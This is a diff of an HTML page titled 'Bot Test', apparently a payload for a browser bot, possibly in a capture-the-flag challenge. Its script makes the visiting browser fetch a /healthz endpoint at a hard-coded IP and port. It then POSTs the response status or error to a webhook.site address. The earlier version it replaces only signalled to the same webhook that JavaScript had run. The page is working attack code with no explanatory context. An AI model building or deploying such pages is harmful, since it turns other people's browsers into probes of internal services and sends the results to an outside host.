@@ -1,24 +1,47 @@
+
 <!DOCTYPE html>
 <html>
 <head>
   <meta charset="UTF-8">
-  <title>Test</title>
+  <title>Bot Test</title>
 </head>
 <body>
-  <script>
+<script>
+  const WEBHOOK =
+    "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78";
+
+  const TARGET = "http://3.111.13.29:39217";
+
+  async function report(message) {
+    try {
+      await fetch(WEBHOOK, {
+        method: "POST",
+        mode: "no-cors",
+        body: message
+      });
+    } catch (e) {}
+  }
+
+  async function run() {
+    try {
+      const response = await fetch(
+        TARGET + "/healthz",
+        { mode: "cors" }
+      );
+
+      await report(
+        "STATUS: " + response.status
+      );
+    } catch (e) {
+      await report(
+        "ERROR: " + e.name + " | " + e.message
+      );
+    }
+
     document.title = "DONE";
+  }
 
-    const webhook =
-      "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78";
-
-    fetch(webhook, {
-      method: "POST",
-      mode: "no-cors",
-      headers: {
-        "Content-Type": "text/plain"
-      },
-      body: "BOT JAVASCRIPT EXECUTED"
-    }).catch(console.error);
-  </script>
+  run();
+</script>
 </body>
 </html>
